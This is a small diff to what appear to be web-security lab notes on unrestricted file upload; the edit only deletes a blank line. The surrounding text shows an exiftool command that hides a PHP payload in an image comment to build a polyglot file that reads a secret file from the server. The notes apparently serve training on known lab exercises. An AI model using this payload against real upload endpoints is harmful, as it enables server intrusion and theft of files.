@@ -35,7 +35,6 @@ We need to know the uploaded file path in order to execute it
 exiftool
 ```
 exiftool -Comment="<?php echo 'START ' . file_get_contents('/home/carlos/secret') . ' END'; ?>" image.jpeg -o polyglot.php
-
 ```
 
 - Unrestricted File upload
